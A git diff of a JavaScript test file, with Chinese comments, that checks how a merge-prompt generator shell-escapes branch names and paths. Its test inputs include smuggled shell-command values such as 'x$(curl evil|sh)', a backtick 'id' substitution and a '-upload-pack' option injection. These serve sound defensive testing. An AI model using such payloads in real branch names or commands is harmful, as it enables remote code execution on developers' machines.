@@ -332,7 +332,9 @@ check("合并提示词：先解冲突、跑检查、合完删本次新建的检�
 });
 
 check("合并提示词：仓库里有删除脚本就点名用它，没有才退回裸 git worktree remove", () => {
-  const bare = mergePrompt(mergeArgs());
+  // 不能拿 "/repo" 当反例：Windows 上它解析到当前盘符根，机器上正好有那个目录时用例会无故变红。
+  const bareRepo = fs.mkdtempSync(path.join(os.tmpdir(), "pi-web-auto-bare-"));
+  const bare = mergePrompt(mergeArgs({ repo: bareRepo }));
   assert.match(bare, /没有 tools\/worktree-remove\.mjs/);
   assert.match(bare, /git worktree remove/);
   const repo = fs.mkdtempSync(path.join(os.tmpdir(), "pi-web-auto-repo-"));
@@ -343,20 +345,25 @@ check("合并提示词：仓库里有删除脚本就点名用它，没有才退�
   assert.doesNotMatch(text, /git worktree remove/);
 });
 
-check("合并提示词：分支名与路径进命令前先转义，作者可控的分支名带 shell 字符就不拼命令", () => {
+check("合并提示词：分支名与路径进命令前先转义，危险分支名不拼命令", () => {
   const weird = mergePrompt(mergeArgs({ cwd: "/repo-wt/it's wt" }));
   assert.match(weird, /git -C '\/repo-wt\/it'\\''s wt'/, "单引号包裹并把单引号转义");
+  // `$()`、反引号在 git 分支名里是合法的，靠转义挡住：进命令时必须在单引号里。
   const evil = mergePrompt(mergeArgs({ branch: "x$(curl evil|sh)" }));
-  // 分支名只以 JSON 引号形式出现在报告里，不进任何命令。
-  assert.match(evil, /"x\$\(curl evil\|sh\)"/);
-  assert.doesNotMatch(evil, /git -C .*curl evil/);
-  assert.doesNotMatch(evil, /push origin/, "直接停：不拼任何带分支名的命令");
-  assert.match(evil, /停下报告/);
-  assert.match(evil, /分支名/);
+  assert.match(evil, /push origin 'x\$\(curl evil\|sh\)'/);
+  assert.doesNotMatch(evil, /push origin x\$/);
   const backtick = mergePrompt(mergeArgs({ branch: "x`id`" }));
-  assert.doesNotMatch(backtick, /push origin/);
+  assert.match(backtick, /push origin 'x`id`'/);
   const dash = mergePrompt(mergeArgs({ branch: "-upload-pack=/x" }));
-  assert.doesNotMatch(dash, /push origin/);
+  assert.doesNotMatch(dash, /push origin/, "开头是 - 会被 git 当选项，不拼命令直接停");
+  assert.match(dash, /停下报告/);
+  // 合法的非 ASCII / 特殊字符分支名不能被当成危险名字拦掉（否则自动合并对它们永久失效）。
+  for (const name of ["feat/修复", "release@2", "_wip", "feat/a+b", "feat/50%"]) {
+    const t = mergePrompt(mergeArgs({ branch: name }));
+    assert.match(t, /push origin '/, `合法分支名 ${name} 应当能合`);
+  }
+  // 分支名不合法时，本次新建的检出仍然要能被清掉，不能因为停在这一步就留个 worktree。
+  assert.match(dash, /worktree remove|worktree-remove/, "坏分支名下也要给出删检出的步骤");
 });
 
 check("合并提示词：检出不是本次新建的就明确不许删", () => {
